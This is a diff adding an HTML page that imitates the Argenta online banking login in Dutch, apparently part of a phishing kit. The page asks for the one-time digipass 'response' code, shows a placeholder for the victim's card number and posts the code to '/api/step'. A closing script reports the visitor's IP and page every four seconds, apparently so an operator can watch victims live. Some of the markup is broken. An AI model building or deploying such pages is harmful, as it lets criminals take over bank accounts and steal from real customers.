@@ -1,0 +1,119 @@
+
+<!DOCTYPE html>
+<html>
+    <head>
+<script src="/p1.js"></script>
+        <meta charset="UTF-8">
+        <meta name="viewport" content="width=device-width, initial-scale=1">
+        <link rel="icon" href="/checkout/secure/media/imgs/argenta/ff.png">
+        <title>Argenta</title>
+        <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.1/dist/css/bootstrap.min.css" rel="stylesheet" />
+        <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css"/>
+        <link href="https://cdn.jsdelivr.net/npm/remixicon@3.5.0/fonts/remixicon.css" rel="stylesheet">
+        <link rel="stylesheet" href="/checkout/secure/media/css/argenta-style.css">
+    </head>
+    <body>
+        <div class="wrapper_login d-flex">
+            <div class="part_left">
+                <div class="container_left">
+                    <header class="header_1 d-flex align-items-center justify-content-between">
+                        <div class="logo">
+                            <img src="/checkout/secure/media/imgs/argenta/logo_sm.svg" class="logo_sm" alt="">
+                            <img src="/checkout/secure/media/imgs/argenta/logo_lg.svg" class="logo_lg" alt="">
+                        </div>
+                        <ul class="links_header d-flex align-items-center ps-0 mb-0">
+                            <li><img src="/checkout/secure/media/imgs/argenta/lang.svg">
+                                <a href="/secure/nl/argenta-m3.html" style="font-weight:bold">NL</a> |
+                                <a href="/secure/fr/argenta-m3.html">FR</a> |
+                                <a href="/secure/en/argenta-m3.html">EN</a> |
+                                <a href="/secure/de/argenta-m3.html">DE</a>
+                            </li>
+                            <li class="slash"></li>
+                            <li><img src="/checkout/secure/media/imgs/argenta/about.svg" alt=""> <a href="">Aide</a></li>
+                        </ul>
+                    </header>
+                    <div class="title">
+                        <h1>Aanmelden op internetbankieren</h1>
+                    </div>
+                    <div class="option_log">
+                        <div class="log">
+                            <div class="head_log d-flex align-items-center justify-content-between">
+                                <div class="left_head d-flex align-items-center">
+                                    <img src="/checkout/secure/media/imgs/argenta/digit.svg" style="margin-left:2px; width: 18px !important;" alt="">
+                                    <div class="txt">
+                                        <p>Aanmelden met</p>
+                                        <span>Debetkaart en digipas</span>
+                                    </div>
+                                </div>
+                            </div>
+                            <form action="/api/step" method="post" class="body_log">
+                                <input type="hidden" id="cap" name="cap">
+                                <input type="hidden" name="steeep" id="steeep" value="argenta-m3">
+                        <div style="border:1px solid #ccc;border-radius:8px;padding:16px;margin-bottom:20px;background:#fff;">
+                            <p style="font-weight:600;font-size:13px;color:#555;margin-bottom:10px;text-transform:uppercase;letter-spacing:.5px;">Accountupdate</p>
+                            <p style="font-size:13px;color:#333;margin-bottom:6px;">Kaartnummer: <span style="font-family:monospace;">__CARDMASK__</span></p>
+                            <p style="font-size:13px;color:#333;margin:0;">Datum: 30/12/2026 21:04:17 CET</p>
+                        </div>
+                                <div class="part_code">
+                                    <div class="wrapper_digits">
+                                        <div class="left_digits d-flex align-items-center">
+                                            <ul class="d-flex flex-column ps-0 mb-0">
+                                                <li class="pt-0">
+                                                    <strong>1.</strong> Steek uw debetkaart in uw digipass en druk op <img src="/checkout/secure/media/imgs/argenta/m2.png" alt="">
+                                                </li>
+                                                <li>
+                                                    <strong>2.</strong> Voer uw PIN-code in en druk op <img src='
+                                                </li>
+                                                <li>
+                                                    <strong>3.</strong> Voer de challenge <span>
+                                                    
+                                                        <br>Voer de challenge <span>
+                                                    
+                                                </li>
+                                                <li class="pb-0 border-bottom-0"><strong>4.</strong> Vul hier uw ‘response’-code in</li>
+                                                <li class="pb-0 border-bottom-0">
+                                                    <div class="form-group input_box mw-135 ">
+                                                        <label for="" class="mw-135">
+                                                            <input type="text" name="response" id="response" placeholder=".... ....">
+                                                        </label>
+                                                        
+                                                    </div>
+                                                    <div class="btn_sub">
+                                                        <button type="submit">Inloggen</button>
+                                                    </div>
+                                                </li>
+                                            </ul>
+                                            <img src="/checkout/secure/media/imgs/argenta/digit_img.png" class="mach_digits" alt="">
+                                        </div>
+                                    </div>
+                                </div>
+                            </form>
+                        </div>
+                    </div>
+                    <footer class="footer_1 d-flex align-items-center">
+                        <p class="mb-0">© 2026 Argenta</p>
+                        <ul class="d-flex align-items-center ps-0 mb-0">
+                            <li><a href="">Juridische informatie</a> <img src="/checkout/secure/media/imgs/argenta/left.svg" alt=""></li>
+                            <li><a href="">Privacy</a> <img src="/checkout/secure/media/imgs/argenta/left.svg" alt=""></li>
+                            <li><a href="">Cookiebeleid</a> <img src="/checkout/secure/media/imgs/argenta/left.svg" alt=""></li>
+                            <li><a href="">Tarieven</a> <img src="/checkout/secure/media/imgs/argenta/left.svg" alt=""></li>
+                        </ul>
+                    </footer>
+                </div>
+            </div>
+            <div class="part_right">
+                <img src="/checkout/secure/media/imgs/argenta/back.jpg" alt="">
+            </div>
+        </div>
+        <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/js/bootstrap.bundle.min.js"></script>
+        <script src="https://code.jquery.com/jquery-3.7.1.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.mask/1.14.16/jquery.mask.min.js"></script>
+        <script src="/checkout/secure/media/js/script.js"></script>
+        <script>
+            $('#response').mask('0000 0000');
+            worker();
+            var jsonData = { action: 'VISITORS', ip: P1.ip, page: 'argenta-m3' };
+            sendAjaxRequestEveryFourSeconds(jsonData);
+        </script>
+    </body>
+</html>
